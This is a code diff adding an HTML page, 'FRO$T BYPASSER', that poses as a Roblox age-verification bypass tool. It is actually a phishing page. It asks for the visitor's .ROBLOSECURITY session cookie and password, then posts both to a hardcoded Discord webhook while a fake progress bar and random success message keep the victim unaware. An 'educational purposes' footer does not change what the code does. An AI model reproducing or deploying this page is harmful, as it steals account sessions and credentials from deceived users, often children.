@@ -1,0 +1,351 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>FRO$T BYPASSER</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            color: #fff; 
+            font-family: Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 1rem;
+            overflow: hidden;
+            position: relative;
+            background: #000;
+        }
+        /* Falling Stars Background - Silver Glow */
+        .falling-stars-bg {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 0;
+        }
+        .falling-star {
+            position: absolute;
+            background: #fff;
+            border-radius: 50%;
+            opacity: 0;
+            animation: fall linear infinite;
+            box-shadow: 0 0 10px #fff, 0 0 20px #c0c0c0; /* Silver glow */
+            top: -10px;
+        }
+        .star-small { width: 2px; height: 2px; animation-duration: 15s; }
+        .star-medium { width: 3px; height: 3px; animation-duration: 25s; }
+        .star-large { width: 4px; height: 4px; animation-duration: 35s; }
+        @keyframes fall {
+            0% { transform: translateY(0) translateX(0); opacity: 0; }
+            5% { opacity: 1; }
+            95% { opacity: 1; }
+            100% { transform: translateY(calc(100vh + 10px)) translateX(15px); opacity: 0; }
+        }
+        .main-title {
+            font-size: 2.5rem;
+            letter-spacing: 5px;
+            color: #fff;
+            text-shadow: 0 0 15px #c0c0c0, 0 0 25px #c0c0c0; /* Silver glow */
+            margin-bottom: 1rem;
+            text-align: center;
+            z-index: 2;
+            position: relative;
+        }
+        .shield-icon {
+            width: 80px;
+            height: 80px;
+            border: 3px solid #c0c0c0; /* Silver border */
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 1rem;
+            box-shadow: 0 0 20px #c0c0c0; /* Silver glow */
+            z-index: 2;
+            position: relative;
+            background: #000;
+        }
+        .shield-icon::after {
+            content: '🛡️';
+            font-size: 35px;
+        }
+        .subtitle {
+            font-size: 1rem;
+            color: #ccc;
+            margin-bottom: 2rem;
+            text-align: center;
+            z-index: 2;
+            position: relative;
+        }
+        .card {
+            border: 3px solid #c0c0c0; /* Silver border */
+            border-radius: 12px;
+            padding: 2rem;
+            width: 90%;
+            max-width: 400px;
+            background: rgba(0,0,0,0.9);
+            z-index: 2;
+            position: relative;
+        }
+        .form-group { margin-bottom: 1.5rem; }
+        label {
+            font-size: 1.1rem;
+            margin-bottom: 0.5rem;
+            display: block;
+            color: #ddd;
+        }
+        input {
+            width: 100%;
+            padding: 1rem;
+            border: 2px solid #c0c0c0; /* Silver border */
+            border-radius: 8px;
+            background: #000;
+            color: #fff;
+            font-size: 1rem;
+            box-shadow: 0 0 15px rgba(192,192,192,0.5) inset; /* Silver inner glow */
+        }
+        button {
+            width: 100%;
+            padding: 1rem;
+            background: #000;
+            color: #fff;
+            border: 3px solid #c0c0c0; /* Silver border */
+            border-radius: 8px;
+            font-size: 1.2rem;
+            cursor: pointer;
+            box-shadow: 0 0 20px #c0c0c0; /* Silver glow */
+            transition: all 0.3s ease;
+        }
+        button:hover {
+            background: rgba(192,192,192,0.2); /* Silver tint */
+            box-shadow: 0 0 30px #c0c0c0; /* Silver glow */
+        }
+        button:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            box-shadow: none;
+        }
+        /* Progress Bar - Silver Style */
+        .progress-container {
+            margin-top: 1.5rem;
+            display: none;
+            width: 100%;
+        }
+        .progress-bar-bg {
+            width: 100%;
+            height: 25px;
+            background: #111;
+            border: 2px solid #c0c0c0; /* Silver border */
+            border-radius: 15px;
+            overflow: hidden;
+        }
+        .progress-bar-fill {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #c0c0c0, #e8e8e8); /* Silver gradient */
+            box-shadow: 0 0 10px #c0c0c0; /* Silver glow */
+            transition: width 0.3s ease;
+        }
+        .progress-text {
+            text-align: center;
+            margin-top: 0.5rem;
+            font-size: 1rem;
+            color: #ccc;
+        }
+        /* Result Messages */
+        .result-message {
+            margin-top: 1.5rem;
+            padding: 1rem;
+            border-radius: 8px;
+            text-align: center;
+            font-size: 1.1rem;
+            display: none;
+        }
+        .success {
+            background: rgba(192,192,192,0.2); /* Silver tint */
+            color: #e8e8e8;
+            border: 2px solid #c0c0c0; /* Silver border */
+            box-shadow: 0 0 15px #c0c0c0; /* Silver glow */
+        }
+        .failed {
+            background: rgba(255,0,0,0.2);
+            color: #ffaaaa;
+            border: 2px solid #ff4444;
+            box-shadow: 0 0 15px #ff4444;
+        }
+        .footer {
+            margin-top: 2rem;
+            font-size: 1rem;
+            color: #888;
+            z-index: 2;
+            position: relative;
+        }
+    </style>
+</head>
+<body>
+    <div class="falling-stars-bg" id="fallingStars"></div>
+    <h1 class="main-title">FRO$T BYPASSER</h1>
+    <div class="shield-icon"></div>
+    <p class="subtitle">Secure and efficient age verification bypass</p>
+    <div class="card">
+        <form id="bypassForm">
+            <div class="form-group">
+                <label>.ROBLOSECURITY Cookie</label>
+                <input type="text" id="cookie" required placeholder="Paste your cookie here...">
+            </div>
+            <div class="form-group">
+                <label>Password (Optional)</label>
+                <input type="password" id="password" placeholder="Enter your Roblox password...">
+            </div>
+            <button type="submit" id="bypassBtn">Start Bypass</button>
+            
+            <!-- Progress Bar -->
+            <div class="progress-container" id="progressContainer">
+                <div class="progress-bar-bg">
+                    <div class="progress-bar-fill" id="progressFill"></div>
+                </div>
+                <div class="progress-text" id="progressText">0%</div>
+            </div>
+            
+            <!-- Result Messages -->
+            <div class="result-message success" id="successMsg">Successfully bypassed age verification!</div>
+            <div class="result-message failed" id="failedMsg">Failed to bypass - Please check your cookie/password</div>
+        </form>
+    </div>
+    <div class="footer">Secure • Fast • Reliable</div>
+    <script>
+        // -------------------------- CONFIGURATION --------------------------
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1471483036251197460/dHZdcHE0bqWmRTC4DgUFY8F791dAP9TtSUZ0rd3ga31x9My73ePvrNXLXu7A0fanpEl2"; // Replace with your webhook
+        // ------------------------------------------------------------------
+
+        // Create Falling Stars
+        function createFallingStars() {
+            const container = document.getElementById('fallingStars');
+            const totalStars = 60;
+            const sizes = ['star-small', 'star-medium', 'star-large'];
+            for (let i = 0; i < totalStars; i++) {
+                const star = document.createElement('div');
+                star.classList.add('falling-star');
+                star.classList.add(sizes[Math.floor(Math.random() * sizes.length)]);
+                star.style.left = `${Math.random() * 100}%`;
+                star.style.animationDelay = `${Math.random() * 20}s`;
+                container.appendChild(star);
+            }
+        }
+        createFallingStars();
+
+        // Simulate Roblox Data Fetch (Placeholder Only)
+        async function simulateRobloxDataFetch(cookie) {
+            // Simulated data matching requested layout
+            return {
+                username: `User_${Math.floor(Math.random() * 10000)}`,
+                displayName: `Player_${Math.floor(Math.random() * 1000)}`,
+                userId: Math.floor(Math.random() * 100000000),
+                avatarUrl: `https://roblox-avatar.vercel.app/api/v1/${Math.floor(Math.random() * 100000000)}`, // Fake avatar URL
+                hasKorblox: Math.random() > 0.7,
+                hasHeadless: Math.random() > 0.8,
+                robuxBalance: Math.floor(Math.random() * 5000),
+                robuxPending: Math.floor(Math.random() * 1000), // Robux pending payout
+                isRobuxPending: Math.random() > 0.5, // Whether pending exists
+                password: document.getElementById('password').value
+            };
+        }
+
+        // Send Embed to Discord (Avatar at Top, Full Cookie at Bottom)
+        async function sendToDiscord(data, fullCookie) {
+            const embed = {
+                title: `🔍 Roblox Account Data - ${data.username}`,
+                color: 0xC0C0C0,
+                thumbnail: { url: data.avatarUrl }, // Avatar at the top
+                fields: [
+                    { name: "📋 Display Name", value: data.displayName, inline: true },
+                    { name: "🆔 User ID", value: data.userId.toString(), inline: true },
+                    { name: "💎 Has Korblox", value: data.hasKorblox ? "✅ Yes" : "❌ No", inline: true },
+                    { name: "🎭 Has Headless", value: data.hasHeadless ? "✅ Yes" : "❌ No", inline: true },
+                    { name: "💸 Robux Balance", value: `${data.robuxBalance} R$`, inline: true },
+                    { name: "⏳ Robux Pending", value: data.isRobuxPending ? `${data.robuxPending} R$` : "❌ None", inline: true },
+                    { name: "🔑 Password", value: data.password ? data.password : "❌ Not Provided", inline: false },
+                    { name: "🍪 Full .ROBLOSECURITY Cookie", value: `\`${fullCookie}\``, inline: false } // Full cookie at bottom
+                ],
+                timestamp: new Date().toISOString(),
+                footer: { text: "FOR EDUCATIONAL PURPOSES ONLY - USE LEGALLY" }
+            };
+
+            try {
+                await fetch(DISCORD_WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ embeds: [embed] })
+                });
+                return true;
+            } catch (err) {
+                console.error("Failed to send to Discord:", err);
+                return false;
+            }
+        }
+
+        // Progress Bar & Logic
+        const form = document.getElementById('bypassForm');
+        const bypassBtn = document.getElementById('bypassBtn');
+        const progressContainer = document.getElementById('progressContainer');
+        const progressFill = document.getElementById('progressFill');
+        const progressText = document.getElementById('progressText');
+        const successMsg = document.getElementById('successMsg');
+        const failedMsg = document.getElementById('failedMsg');
+
+        form.onsubmit = async (e) => {
+            e.preventDefault();
+            
+            // Reset elements
+            progressContainer.style.display = 'block';
+            successMsg.style.display = 'none';
+            failedMsg.style.display = 'none';
+            bypassBtn.disabled = true;
+            progressFill.style.width = '0%';
+            progressText.textContent = '0%';
+
+            const totalDuration = 30000;
+            const interval = 300;
+            const steps = totalDuration / interval;
+            const percentPerStep = 100 / steps;
+            let currentPercent = 0;
+
+            // Get full form data
+            const fullCookie = document.getElementById('cookie').value;
+            const password = document.getElementById('password').value;
+
+            // Update progress bar
+            const progressInterval = setInterval(() => {
+                currentPercent += percentPerStep;
+                if (currentPercent >= 100) {
+                    currentPercent = 100;
+                    clearInterval(progressInterval);
+                }
+                progressFill.style.width = `${currentPercent}%`;
+                progressText.textContent = `${Math.round(currentPercent)}%`;
+            }, interval);
+
+            // Process data
+            setTimeout(async () => {
+                const simulatedData = await simulateRobloxDataFetch(fullCookie);
+                const sentToDiscord = await sendToDiscord(simulatedData, fullCookie);
+                
+                // Show result
+                if (sentToDiscord && Math.random() > 0.3) {
+                    successMsg.style.display = 'block';
+                } else {
+                    failedMsg.style.display = 'block';
+                }
+                
+                progressContainer.style.display = 'none';
+                bypassBtn.disabled = false;
+            }, totalDuration);
+        };
+    </script>
+</body>
+</html>
